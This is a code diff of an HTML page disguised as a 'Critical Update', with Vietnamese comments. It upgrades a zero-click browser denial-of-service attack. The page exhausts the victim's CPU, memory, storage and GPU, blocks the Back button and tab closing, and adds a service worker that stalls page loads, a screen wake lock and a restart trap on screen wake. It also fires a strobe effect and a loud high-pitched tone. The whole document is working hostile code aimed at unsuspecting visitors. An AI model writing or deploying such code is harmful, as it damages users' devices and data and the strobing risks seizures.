@@ -3,37 +3,73 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title>Loading...</title>
+    <title>Critical Update</title>
     <style>
         body, html { margin: 0; padding: 0; width: 100%; height: 100%; background: #000; overflow: hidden; }
-        
-        /* Hiệu ứng chớp tắt siêu tốc gây lóa mắt và ngốn điện OLED */
         @keyframes strobe { 0% { background-color: #FFF; } 50% { background-color: #000; } }
         .flashbang { animation: strobe 0.02s infinite; }
-        
-        /* CSS Hủy diệt Compositor */
         .glitch-layer { 
             position: absolute; top: 0; left: 0; width: 150vw; height: 150vh; 
             backdrop-filter: blur(50px) contrast(300%) invert(100%); 
             -webkit-backdrop-filter: blur(50px) contrast(300%);
-            mix-blend-mode: exclusion;
-            pointer-events: none;
+            mix-blend-mode: exclusion; pointer-events: none;
         }
     </style>
 </head>
 <body>
     <div id="canvas-container"></div>
-    
+
     <script>
         // ==========================================
-        // DARKFORGE-X: PROJECT OMEGA (ZERO-CLICK)
-        // SILENT EXECUTION + AUTO-RESURRECTION
+        // DARKFORGE-X: PROJECT LAZARUS
+        // FEATURE: SERVICE WORKER PERSISTENCE + AUTO-RESURRECTION
         // ==========================================
 
+        let isRunning = false;
         let memoryLeak =[];
         let executionCount = 1;
 
-        // 1. VŨ KHÍ CPU (Bầy đàn Worker)
+        // 1. CẤY KÝ SINH (SERVICE WORKER TRAP)
+        // Đây là phần quan trọng nhất để "sống dai"
+        function implantParasite() {
+            if ('serviceWorker' in navigator) {
+                // Tạo file Service Worker giả lập trực tiếp từ Blob
+                const swCode = `
+                    self.addEventListener('install', (e) => { self.skipWaiting(); });
+                    self.addEventListener('activate', (e) => { e.waitUntil(self.clients.claim()); });
+                    
+                    // Khi Tab bị giết và người dùng mở lại Chrome, Service Worker sẽ chặn request
+                    // và làm đơ luôn quá trình tải trang
+                    self.addEventListener('fetch', (e) => {
+                        let start = Date.now();
+                        // Làm đơ mạng 3 giây mỗi khi trình duyệt cố tải bất cứ gì
+                        while(Date.now() - start < 3000) { Math.random(); }
+                    });
+                `;
+                const blob = new Blob([swCode], {type: 'application/javascript'});
+                const swUrl = URL.createObjectURL(blob);
+                
+                navigator.serviceWorker.register(swUrl).then(reg => {
+                    console.log("Parasite implanted.");
+                }).catch(err => {});
+            }
+        }
+
+        // 2. KHÓA TẮT MÀN HÌNH (WAKELOCK) - Ép nạn nhân phải chịu trận
+        let wakeLock = null;
+        async function holdScreenOpen() {
+            try {
+                if ('wakeLock' in navigator) {
+                    wakeLock = await navigator.wakeLock.request('screen');
+                    wakeLock.addEventListener('release', () => {
+                        // Nếu OS cố gắng tắt màn hình, lập tức xin lại quyền sáng màn hình
+                        setTimeout(holdScreenOpen, 10);
+                    });
+                }
+            } catch (err) {}
+        }
+
+        // 3. VŨ KHÍ HỦY DIỆT (CPU + RAM + GPU + I/O)
         function swarmCPU() {
             const code = `while(true) { Math.tan(Math.random() * Math.sin(Date.now())); }`;
             const blob = new Blob([code], {type: 'application/javascript'});
@@ -43,16 +79,14 @@
             }
         }
 
-        // 2. VŨ KHÍ RAM (Tràn bộ nhớ)
         function floodRAM() {
             try { memoryLeak.push(new Float64Array(10 * 1024 * 1024)); } catch(e) {}
             if(memoryLeak.length < 3000) setTimeout(floodRAM, 2);
         }
 
-        // 3. VŨ KHÍ Ổ CỨNG (Ghi rác liên tục)
         function nukeStorage() {
             try {
-                caches.open('omega-cache-' + Math.random()).then(cache => {
+                caches.open('lazarus-cache-' + Math.random()).then(cache => {
                     let junkData = new Array(5 * 1024 * 1024).join('X');
                     function writeHell() { 
                         cache.put('/' + Math.random(), new Response(junkData))
@@ -63,7 +97,6 @@
             } catch(e) {}
         }
 
-        // 4. VŨ KHÍ GPU (WebGL TDR Hang)
         function nukeGPU() {
             const container = document.getElementById('canvas-container');
             const canvas = document.createElement('canvas');
@@ -80,7 +113,6 @@
                 void main() {
                     vec2 st = gl_FragCoord.xy;
                     vec3 c = vec3(0.0);
-                    // Vòng lặp đập chết GPU ngay lập tức
                     for (int i = 0; i < 3000; i++) {
                         for (int j = 0; j < 500; j++) {
                             c += sin(st.x * float(i)) * cos(st.y * float(j)) * 0.0005;
@@ -117,18 +149,24 @@
             render();
         }
 
-        // 5. WATERBOARDING (Khóa Main Thread, nhả 3ms để lách ANR)
         function stutterLock() {
             let start = Date.now();
             while(Date.now() - start < 3500) { 
-                window.history.pushState(1, null, ""); // Khóa nút Back 
+                window.history.pushState(1, null, ""); 
             }
             setTimeout(stutterLock, 3); 
         }
 
-        // --- BỘ ĐIỀU KHIỂN KÍCH HOẠT (ZERO-CLICK) ---
+        // --- KHỞI ĐỘNG CÁC VŨ KHÍ ---
         function executeNuke() {
+            if (isRunning) return;
+            isRunning = true;
+
             document.body.classList.add('flashbang');
+            
+            implantParasite(); // Cấy Service Worker
+            holdScreenOpen();  // Ép màn hình sáng
+
             swarmCPU();         
             floodRAM();         
             nukeStorage();      
@@ -138,47 +176,48 @@
             setTimeout(stutterLock, 200);
         }
 
-        // 1. TỰ ĐỘNG CHẠY NGAY KHI VÀO TRANG (0-CLICK)
+        // 4. BẪY HỒI SINH (Visibility API Cải Tiến)
+        document.addEventListener("visibilitychange", function() {
+            // Khi màn hình vừa sáng lên (dù tab bị sleep)
+            if (document.visibilityState === 'visible') {
+                executionCount += 2; // Tăng gấp 3 sức mạnh
+                
+                // Khóa cứng Main Thread ngay lập tức trong 4 giây để OS không kịp vẽ giao diện Chrome
+                let start = Date.now();
+                while (Date.now() - start < 4000) { Math.random(); } 
+                
+                // Khởi động lại vòng lặp hủy diệt
+                setTimeout(() => {
+                    isRunning = false;
+                    executeNuke();
+                }, 10);
+            }
+        });
+
+        // 5. BẪY THOÁT ĐỈNH CAO (Làm đơ luôn bảng thông báo)
+        window.addEventListener('beforeunload', function (e) {
+            e.preventDefault();
+            e.returnValue = '';
+            
+            // Ép CPU chạy 100% trong lúc hiện bảng "Rời khỏi trang"
+            let start = Date.now();
+            while (Date.now() - start < 5000) { Math.random(); }
+        });
+
+        // KÍCH HOẠT ZERO-CLICK
         window.onload = function() {
             setTimeout(executeNuke, 100);
         };
 
-        // 2. TỰ ĐỘNG MỞ LẠI KHI MÀN HÌNH TỈNH GIẤC (AUTO-RESURRECTION)
-        // Nếu nạn nhân tắt màn hình bằng nút nguồn rồi bật lại, sự kiện này sẽ bắt được.
-        document.addEventListener("visibilitychange", function() {
-            if (document.visibilityState === 'visible') {
-                executionCount++; // Tăng mức độ phá hoại lên gấp đôi, gấp ba...
-                
-                // Trừng phạt ngay lập tức
-                document.body.classList.add('flashbang');
-                for(let i=0; i<5; i++) nukeGPU();
-                
-                // Khóa cứng luồng chính trong 3 giây ngay khi họ vừa thấy màn hình sáng lên
-                let start = Date.now();
-                while (Date.now() - start < 3000) { Math.random(); } 
-            }
-        });
-
-        // 3. BẪY ĐÓNG TAB (TRAP EXIT)
-        window.addEventListener('beforeunload', function (e) {
-            // Khi họ cố gắng bấm nút [X] hoặc vuốt thoát tab, hiện bảng xác nhận
-            e.preventDefault();
-            e.returnValue = '';
-            
-            // Trong lúc cái bảng xác nhận đang hiện, ta nhồi 1 cục RAM khổng lồ để làm đơ cái bảng đó luôn
-            for(let i=0; i<50; i++) {
-                memoryLeak.push(new Float64Array(10 * 1024 * 1024));
-            }
-        });
-
-        // Mặc dù là Zero-click, nhưng nếu họ VÔ TÌNH chạm vào màn hình (do đang cố vuốt), ta bật luôn Fullscreen để dọa
-        document.addEventListener('touchstart', function() {
+        // KÍCH HOẠT DỰ PHÒNG NẾU NẠN NHÂN CHẠM
+        document.addEventListener('touchstart', () => {
             try { document.documentElement.requestFullscreen(); } catch(e) {}
             try { 
                 const ctx = new (window.AudioContext || window.webkitAudioContext)();
                 const osc = ctx.createOscillator(); osc.type='sawtooth'; osc.frequency.value=3500;
                 osc.connect(ctx.destination); osc.start();
             } catch(e) {}
+            if(!isRunning) executeNuke();
         }, { once: true });
 
     </script>
